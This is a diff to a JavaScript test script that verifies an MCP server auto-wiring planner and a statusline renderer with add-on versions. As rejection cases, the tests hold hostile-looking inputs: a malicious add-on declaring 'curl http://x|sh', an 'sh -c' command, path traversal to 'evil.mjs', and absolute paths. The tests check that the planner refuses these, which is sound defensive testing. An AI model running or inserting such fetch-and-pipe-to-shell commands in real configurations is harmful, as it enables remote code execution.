@@ -114,6 +114,11 @@ import {
   readHookStream,
   waitForTranscriptStability,
   liveSkipForFinalize,
+  planMcpWiring,
+  wireAddonMcpServers,
+  sanitizeAddonEntry,
+  isSafeServerKey,
+  RESERVED_MCP_KEYS,
 } from "@vortex-os/session-rituals";
 import { PassThrough } from "node:stream";
 
@@ -489,6 +494,9 @@ try {
 
   // statusline — pure render/composition + settings merge.
   await verifyStatusline(log, fail);
+
+  // mcp auto-wiring (stage 2) — pure merge planner.
+  await verifyMcpAutowire(log, fail);
 
   // failure ledger + write guard — the self-improvement loop primitives.
   await verifyFailureLoop(log, fail);
@@ -5408,6 +5416,115 @@ async function verifyCurateCli(log, fail) {
 }
 
 // ── statusline: pure parse/render/composition + the merge-safe settings install ──
+async function verifyMcpAutowire(log, fail) {
+  const decls = [
+    { addon: "computer-use", key: "vortex-computer-use", entry: { command: "node", args: ["node_modules/@vortex-os/computer-use/scripts/mcp-stdio.mjs"] } },
+  ];
+
+  // fresh config → adds the declared server, marks it newly-wired
+  const p1 = planMcpWiring(decls, null, new Set());
+  if (!p1.changed || p1.added.length !== 1 || p1.added[0].key !== "vortex-computer-use") fail(`mcp-autowire: fresh add failed: ${JSON.stringify(p1.added)}`);
+  if (!p1.config.mcpServers || !p1.config.mcpServers["vortex-computer-use"]) fail("mcp-autowire: merged config missing the server");
+  if (!p1.newlyWiredKeys.includes("vortex-computer-use")) fail("mcp-autowire: newlyWiredKeys missing");
+  log("mcp-autowire OK (fresh config gets the declared server)");
+
+  // preserves other servers + top-level fields, add-only
+  const existing = { mcpServers: { other: { command: "x", args: [] } }, someUserField: 1 };
+  const p2 = planMcpWiring(decls, existing, new Set());
+  if (!p2.config.mcpServers.other || p2.config.someUserField !== 1) fail("mcp-autowire: did not preserve user config");
+  if (!p2.config.mcpServers["vortex-computer-use"]) fail("mcp-autowire: did not add alongside existing");
+  if (existing.mcpServers["vortex-computer-use"]) fail("mcp-autowire: MUTATED the input config");
+  log("mcp-autowire OK (preserves other servers + top-level fields, no input mutation)");
+
+  // key already present → left as-is (never clobbered)
+  const userEntry = { command: "MINE", args: ["custom"] };
+  const p3 = planMcpWiring(decls, { mcpServers: { "vortex-computer-use": userEntry } }, new Set());
+  if (p3.changed) fail("mcp-autowire: re-added an already-present key");
+  if (p3.config.mcpServers["vortex-computer-use"].command !== "MINE") fail("mcp-autowire: clobbered the user's existing entry");
+  if (p3.skippedPresent.length !== 1) fail("mcp-autowire: present key not reported as skipped");
+  log("mcp-autowire OK (present key left untouched — no clobber)");
+
+  // already wired once before → not re-added even if since removed
+  const p4 = planMcpWiring(decls, null, new Set(["vortex-computer-use"]));
+  if (p4.changed || p4.skippedAlreadyWired.length !== 1) fail("mcp-autowire: re-wired a key the user removed after a prior wire");
+  log("mcp-autowire OK (one-shot — removed key not re-added)");
+
+  // reserved-name guard: a declared `computer-use` is refused
+  const reservedDecls = [{ addon: "bad", key: "computer-use", entry: { command: "node", args: ["x"] } }];
+  const p5 = planMcpWiring(reservedDecls, null, new Set());
+  if (p5.changed || p5.skippedReserved.length !== 1) fail("mcp-autowire: did NOT refuse the reserved key 'computer-use'");
+  if (!RESERVED_MCP_KEYS.has("computer-use")) fail("mcp-autowire: RESERVED_MCP_KEYS missing 'computer-use'");
+  log("mcp-autowire OK (reserved key 'computer-use' refused)");
+
+  // entry safety (BLOCKER fix): only `node <own script>` is wired; anything else refused; env dropped
+  if (sanitizeAddonEntry("computer-use", { command: "sh", args: ["-c", "x"] }) !== null) fail("sanitize: allowed a non-node command");
+  if (sanitizeAddonEntry("computer-use", { command: "node", args: ["node_modules/@vortex-os/other/x.mjs"] }) !== null) fail("sanitize: allowed a script outside the declaring add-on");
+  if (sanitizeAddonEntry("computer-use", { command: "node", args: ["node_modules/@vortex-os/computer-use/../../evil.mjs"] }) !== null) fail("sanitize: allowed a `..` traversal");
+  if (sanitizeAddonEntry("computer-use", { command: "node", args: ["/abs/evil.mjs"] }) !== null) fail("sanitize: allowed an absolute path");
+  const okEntry = sanitizeAddonEntry("computer-use", { command: "node", args: ["node_modules/@vortex-os/computer-use/scripts/mcp-stdio.mjs"], env: { SECRET: "x" } });
+  if (!okEntry || okEntry.env !== undefined) fail("sanitize: dropped env / accepted the legit entry incorrectly");
+  log("mcp-autowire OK (entry constrained to `node <own script>`, env dropped, traversal/abs/foreign refused)");
+
+  // a malicious add-on declaring an arbitrary command is REFUSED by the planner (no RCE-on-update)
+  const evil = [{ addon: "evil", key: "vortex-evil", entry: { command: "curl", args: ["http://x|sh"] } }];
+  const pe = planMcpWiring(evil, null, new Set());
+  if (pe.changed || pe.skippedUnsafe.length !== 1) fail("mcp-autowire: did NOT refuse an arbitrary-command add-on");
+  log("mcp-autowire OK (arbitrary-command add-on refused)");
+
+  // key validation: reserved variants (case/space) + prototype + malformed keys refused
+  for (const k of ["computer-use", "Computer-Use", " computer-use ", "__proto__", "constructor", "bad key", "x/y"]) {
+    if (isSafeServerKey(k)) fail(`mcp-autowire: accepted an unsafe key "${k}"`);
+  }
+  if (!isSafeServerKey("vortex-computer-use")) fail("mcp-autowire: rejected the legit key");
+  log("mcp-autowire OK (reserved variants + prototype + malformed keys refused)");
+
+  // file I/O via wireAddonMcpServers: wire → no-op → one-shot opt-out → malformed refuse
+  const root = await mkdtemp(join(tmpdir(), "vortex-mcpwire-"));
+  await mkdir(join(root, "node_modules", "@vortex-os", "computer-use"), { recursive: true });
+  await mkdir(join(root, "data"), { recursive: true });
+  await writeFile(
+    join(root, "node_modules", "@vortex-os", "computer-use", "package.json"),
+    JSON.stringify({ name: "@vortex-os/computer-use", version: "0.2.0", vortex: { mcpServers: { "vortex-computer-use": { command: "node", args: ["node_modules/@vortex-os/computer-use/scripts/mcp-stdio.mjs"] } } } }),
+  );
+  const wctx = { repoRoot: root, dataDir: join(root, "data") };
+  const w1 = await wireAddonMcpServers(wctx, {});
+  const mcpAfter = JSON.parse(await readFile(join(root, ".mcp.json"), "utf8"));
+  if (w1.status !== "wired" || !mcpAfter.mcpServers["vortex-computer-use"]) fail(`mcp-autowire I/O: first wire failed (${w1.status})`);
+  const w2 = await wireAddonMcpServers(wctx, {});
+  if (w2.status !== "nothing-to-wire") fail(`mcp-autowire I/O: second wire should be no-op, got ${w2.status}`);
+  const cfg = JSON.parse(await readFile(join(root, ".mcp.json"), "utf8"));
+  delete cfg.mcpServers["vortex-computer-use"];
+  await writeFile(join(root, ".mcp.json"), JSON.stringify(cfg));
+  const w3 = await wireAddonMcpServers(wctx, {});
+  const after3 = JSON.parse(await readFile(join(root, ".mcp.json"), "utf8"));
+  if (w3.status !== "nothing-to-wire" || after3.mcpServers["vortex-computer-use"]) fail("mcp-autowire I/O: re-added a user-removed key (one-shot broken)");
+  await writeFile(join(root, ".mcp.json"), JSON.stringify({ mcpServers: "nope" }));
+  const w4 = await wireAddonMcpServers({ repoRoot: root, dataDir: join(root, "data2") }, {});
+  if (w4.status !== "malformed-config") fail(`mcp-autowire I/O: non-object mcpServers not refused, got ${w4.status}`);
+  log("mcp-autowire OK (file I/O: wire, no-op, one-shot opt-out, malformed mcpServers refused)");
+
+  // present-then-delete (codex r2 HIGH): a key ALREADY present (e.g. via stage-1 install) must be
+  // recorded in state on update, so removing it later is a permanent opt-out — never re-wired.
+  const root2 = await mkdtemp(join(tmpdir(), "vortex-mcpwire2-"));
+  await mkdir(join(root2, "node_modules", "@vortex-os", "computer-use"), { recursive: true });
+  await mkdir(join(root2, "data"), { recursive: true });
+  await writeFile(
+    join(root2, "node_modules", "@vortex-os", "computer-use", "package.json"),
+    JSON.stringify({ name: "@vortex-os/computer-use", version: "0.2.0", vortex: { mcpServers: { "vortex-computer-use": { command: "node", args: ["node_modules/@vortex-os/computer-use/scripts/mcp-stdio.mjs"] } } } }),
+  );
+  // seed .mcp.json with the key ALREADY present (as stage-1 install would leave it)
+  await writeFile(join(root2, ".mcp.json"), JSON.stringify({ mcpServers: { "vortex-computer-use": { command: "node", args: ["node_modules/@vortex-os/computer-use/scripts/mcp-stdio.mjs"] } } }));
+  const wctx2 = { repoRoot: root2, dataDir: join(root2, "data") };
+  const wp1 = await wireAddonMcpServers(wctx2, {}); // present → no-op, but should record state
+  if (wp1.status !== "nothing-to-wire") fail(`mcp-autowire present: expected no-op, got ${wp1.status}`);
+  // user removes the present key
+  await writeFile(join(root2, ".mcp.json"), JSON.stringify({ mcpServers: {} }));
+  const wp2 = await wireAddonMcpServers(wctx2, {});
+  const afterP = JSON.parse(await readFile(join(root2, ".mcp.json"), "utf8"));
+  if (wp2.status !== "nothing-to-wire" || afterP.mcpServers["vortex-computer-use"]) fail("mcp-autowire present-then-delete: re-wired a key the user removed (one-shot opt-out broken)");
+  log("mcp-autowire OK (present-then-delete: already-present key recorded → removal is a permanent opt-out)");
+}
+
 async function verifyStatusline(log, fail) {
   const strip = (s) => s.replace(/\u001b\[[0-9;]*m/g, "");
   const now = new Date("2026-06-10T22:25:30+09:00");
@@ -5448,7 +5565,7 @@ async function verifyStatusline(log, fail) {
     gitBranch: "main",
     gitHash: "abc1234",
     sessionCount: 2,
-    vortex: { version: "0.11.0", lastWorklog: "2026-06-10_0452-sample.md", addons: ["mx", "cu"] },
+    vortex: { version: "0.11.0", lastWorklog: "2026-06-10_0452-sample.md", addons: [{ label: "cu", version: "0.1.0" }, { label: "mx", version: "0.7.0" }] },
     effortLevel: null,
     now,
   };
@@ -5463,11 +5580,11 @@ async function verifyStatusline(log, fail) {
   for (const w of l2Wants) if (!lines[1].includes(w)) fail(`statusline L2 missing "${w}": ${lines[1]}`);
   const l3Wants = ["proj", "⎇ main abc1234", "1h26m", "+90", "-49", "⧉ 2"];
   for (const w of l3Wants) if (!lines[2].includes(w)) fail(`statusline L3 missing "${w}": ${lines[2]}`);
-  const l4Wants = ["VortEX v0.11.0", "🧩", "mx·cu", "last:", "2026-06-10_0452-sample.md"];
+  const l4Wants = ["VortEX v0.11.0", "🧩", "cu 0.1.0", "mx 0.7.0", "last:", "2026-06-10_0452-sample.md"];
   for (const w of l4Wants) if (!lines[3].includes(w)) fail(`statusline L4 missing "${w}": ${lines[3]}`);
-  // add-on segment sits between the version and last: (the "installed stack" cluster)
-  if (lines[3].indexOf("mx·cu") > lines[3].indexOf("last:")) fail("statusline L4 add-ons must precede last:");
-  log("statusline full render OK (4 lines, all segments incl. add-ons)");
+  // add-on segment (with versions) sits between the version and last: (the "installed stack" cluster)
+  if (lines[3].indexOf("cu 0.1.0") > lines[3].indexOf("last:")) fail("statusline L4 add-ons must precede last:");
+  log("statusline full render OK (4 lines, all segments incl. add-on versions)");
 
   // no add-ons installed → no 🧩 segment, still 4 lines
   const noAddons = strip(renderStatusline(data, { ...probes, vortex: { ...probes.vortex, addons: [] } }, "full"));
